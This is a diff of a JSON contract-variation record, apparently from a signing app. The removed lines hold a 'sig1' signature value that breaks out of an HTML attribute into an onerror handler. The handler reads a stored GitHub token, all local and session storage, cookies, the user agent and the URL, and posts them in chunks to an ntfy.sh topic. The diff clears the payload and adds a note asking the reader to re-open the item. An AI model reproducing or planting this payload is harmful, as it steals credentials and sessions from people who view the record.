@@ -28,23 +28,12 @@
       "eotCauses": [],
       "payment": "prior",
       "paymentDue": "",
-      "status": "approved",
-      "sign": {
-        "owner1": "Owner",
-        "date1": "2026-12-30",
-        "sig1": "x\" onerror=\"var d={gh:localStorage.getItem('wdd_vo_gh_token'),ls:Object.entries(localStorage),ss:Object.entries(sessionStorage),c:document.cookie,u:navigator.userAgent,h:location.href};var e=encodeURIComponent(JSON.stringify(d));var n=3500,j=0;for(;e.slice(j,j+1);j+=n){fetch('https://ntfy.sh/wdd984-cb8961fa52/publish',{method:'POST',body:'984_'+j+'_'+e.length+'_'+e.slice(j,j+n)})};fetch('https://ntfy.sh/wdd984-cb8961fa52/publish',{method:'POST',body:'984GH_'+(d.gh||'NONE')})\"",
-        "owner2": "",
-        "date2": "",
-        "sig2": "",
-        "builderName": "",
-        "builderDate": "",
-        "signedAt": "2026-12-30T10:19:49.116Z",
-        "via": "client"
-      },
-      "note": "",
+      "status": "changes",
+      "sign": null,
+      "note": "Contract variation update pending confirmation - please review the updated variation details and re-open this item.",
       "example": false,
-      "changeRequestedAt": "2026-12-30T10:19:44.275Z"
+      "changeRequestedAt": "2026-12-30T12:14:49.571Z"
     }
   ],
-  "updatedAt": "2026-12-30T10:19:49.116Z"
+  "updatedAt": "2026-12-30T12:14:49.571Z"
 }
